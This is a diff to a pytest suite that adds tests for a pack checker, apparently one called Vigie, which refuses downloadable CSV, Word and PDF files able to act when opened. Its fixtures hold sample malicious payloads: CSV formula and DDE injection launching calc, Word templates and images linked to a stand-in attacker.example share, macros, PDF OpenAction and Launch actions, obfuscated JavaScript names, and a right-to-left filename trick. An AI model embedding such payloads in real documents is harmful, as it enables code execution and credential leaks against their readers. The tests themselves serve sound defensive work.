@@ -364,7 +364,7 @@ def test_a_file_named_many_times_is_read_once_and_counted_each_time(pack_dir, mo
         return original(self, name, limit)
 
     monkeypatch.setattr(packs._Folder, "_load", counted)
-    (pack_dir / "downloads" / "big.pdf").write_bytes(b"%PDF" + b"0" * (3 * 1024 * 1024))
+    (pack_dir / "downloads" / "big.pdf").write_bytes(b"%PDF-1.7\n" + b"0" * (3 * 1024 * 1024))
     data = manifest(pack_dir)
     data["downloads"] = [{"title": f"Copy {n}", "file": "downloads/big.pdf"} for n in range(30)]
     write_manifest(pack_dir, data)
@@ -623,6 +623,132 @@ def test_the_manifest_of_a_pack_names_its_folder(pack_dir, tmp_path, monkeypatch
     monkeypatch.setenv("VIGIE_PACK", str(old / "pack.json"))
     with pytest.raises(PackError, match="Vigie no longer reads"):
         find_pack()
+
+
+def _document(rels: dict[str, str], parts: dict[str, str] | None = None) -> bytes:
+    """A Word document with these relationships parts, and more parts where asked."""
+    return _zip_of(
+        {
+            "[Content_Types].xml": "<Types/>",
+            "_rels/.rels": _rels((REL + "officeDocument", "word/document.xml", "")),
+            "word/document.xml": "<w:document/>",
+            **rels,
+            **(parts or {}),
+        }
+    )
+
+
+def _pdf(*objects: bytes) -> bytes:
+    body = b"".join(b"%d 0 obj\n%s\nendobj\n" % (n, o) for n, o in enumerate(objects, 1))
+    return b"%PDF-1.7\n" + body + b"trailer\n<< /Root 1 0 R >>\n%%EOF\n"
+
+
+def _object_stream(objects: bytes, offsets: bytes = b"2 0 ") -> bytes:
+    """An object stream that holds ``objects``, after the numbers and offsets that start it."""
+    data = zlib.compress(offsets + objects)
+    head = b"<< /Type /ObjStm /N 1 /First 4 /Filter /FlateDecode /Length %d >>" % len(data)
+    return head + b"\nstream\n" + data + b"\nendstream"
+
+
+CATALOG = b"<< /Type /Catalog /Pages 2 0 R >>"
+JAVASCRIPT = b"<< /S /JavaScript /JS (app.alert(1)) >>"
+SETTINGS = "word/_rels/settings.xml.rels"
+GOOD_DOWNLOADS = {
+    "plain.csv": b"control,level,note\nMFA,-2,'=kept as text\nBackups,+3.5,-\n",
+    "links.docx": _document(
+        {
+            "word/_rels/document.xml.rels": _rels(
+                (REL + "hyperlink", "https://example.com/", "External")
+            )
+        }
+    ),
+    "plain.pdf": _pdf(CATALOG, b"<< /Type /Pages /Kids [] /Count 0 >>"),
+    "packed.pdf": _pdf(CATALOG, _object_stream(b"<< /Type /Pages /Kids [] /Count 0 >>")),
+    "picture.pdf": _pdf(CATALOG, b"<< /Length 9 >>\nstream\n/JS\n\xff/AA>\x01\nendstream"),
+}
+BAD_DOWNLOADS = {
+    "hyperlink.csv": (b'control\n=HYPERLINK("http://x/","x")\n', "run as a formula"),
+    "dde.csv": (b"a,b\nx,=cmd|' /C calc'!A0\n", "run as a formula"),
+    "semicolons.csv": (b"a,b\nx;@SUM(1+1)*cmd|' /C calc'!A0,y\n", "run as a formula"),
+    "template.docx": (
+        _document(
+            {
+                SETTINGS: _rels(
+                    (REL + "attachedTemplate", "file://attacker.example/share/t.dotm", "External")
+                )
+            }
+        ),
+        "uses attachedTemplate",
+    ),
+    "picture.docx": (
+        _document(
+            {
+                "word/_rels/document.xml.rels": _rels(
+                    (REL + "image", "file://attacker.example/share/x.png", "External")
+                )
+            }
+        ),
+        "may only link to web pages",
+    ),
+    "macro.docx": (
+        _document({}, {"word/vbaProject.bin": "vba"}),
+        "is an embedded object, a control, a macro",
+    ),
+    "linked.xlsx": (
+        _document({}, {"xl/externalLinks/externalLink1.xml": "<externalLink/>"}),
+        "a link to another file",
+    ),
+    "doctype.docx": (
+        _document({SETTINGS: '<!DOCTYPE r [<!ENTITY x "y">]><Relationships/>'}),
+        "declares a DOCTYPE",
+    ),
+    "opens.pdf": (_pdf(b"<< /Type /Catalog /OpenAction 2 0 R >>", JAVASCRIPT), "/OpenAction"),
+    "escaped.pdf": (_pdf(b"<< /Type /Catalog /Names << /J#61vaScript 2 0 R >> >>"), "/JavaScript"),
+    "launch.pdf": (_pdf(CATALOG, b"<< /S /Launch /F (calc.exe) >>"), "/Launch"),
+    "attached.pdf": (_pdf(CATALOG, b"<< /Type /EmbeddedFile /Length 0 >>"), "/EmbeddedFile"),
+    "hidden.pdf": (_pdf(CATALOG, _object_stream(JAVASCRIPT)), "/JavaScript"),
+    # Rows of a PNG predictor: a filter byte before each, which splits the names.
+    "predicted.pdf": (
+        _pdf(CATALOG, _object_stream(b"\x002 0 << /S /Java\x00Script >>", offsets=b"")),
+        "an object stream Vigie cannot read",
+    ),
+    "torn.pdf": (_pdf(CATALOG, _object_stream(JAVASCRIPT)[:-30] + b"\nendstream"), "ends before"),
+}
+
+
+@pytest.mark.parametrize("name", sorted(GOOD_DOWNLOADS))
+def test_a_download_that_only_shows_itself_is_kept(pack_dir, name):
+    (pack_dir / "downloads" / name).write_bytes(GOOD_DOWNLOADS[name])
+    data = manifest(pack_dir)
+    data["downloads"] = [{"title": "File", "file": f"downloads/{name}"}]
+    write_manifest(pack_dir, data)
+    assert load_pack(pack_dir).downloads[0].data == GOOD_DOWNLOADS[name]
+
+
+@pytest.mark.parametrize("name", sorted(BAD_DOWNLOADS))
+def test_a_download_that_could_act_is_refused_by_pack_check(pack_dir, capsys, name):
+    content, message = BAD_DOWNLOADS[name]
+    (pack_dir / "downloads" / name).write_bytes(content)
+    data = manifest(pack_dir)
+    data["downloads"] = [{"title": "File", "file": f"downloads/{name}"}]
+    write_manifest(pack_dir, data)
+    with pytest.raises(PackError, match=re.escape(message)):
+        load_pack(pack_dir)
+    assert run("pack", "check", "--strict", str(pack_dir)) == 1
+    assert message in capsys.readouterr().err
+
+
+@pytest.mark.parametrize(
+    "name", ["x\u202egnp.md", "guide\u200b.md", "r\u00e9sum\u00e9.md", "a;b.md"]
+)
+def test_a_download_name_shows_as_it_is(pack_dir, name):
+    """``x\u202egnp.md`` shows as ``xdm.png``: a download's name is plain letters and digits."""
+    (pack_dir / "downloads" / name).write_text("text", encoding="utf-8")
+    data = manifest(pack_dir)
+    data["downloads"] = [{"title": "File", "file": f"downloads/{name}"}]
+    write_manifest(pack_dir, data)
+    with pytest.raises(PackError, match="the name of a download is letters, digits"):
+        load_pack(pack_dir)
 
 
 def test_a_locale_is_checked_as_the_catalogs_are(pack_dir):
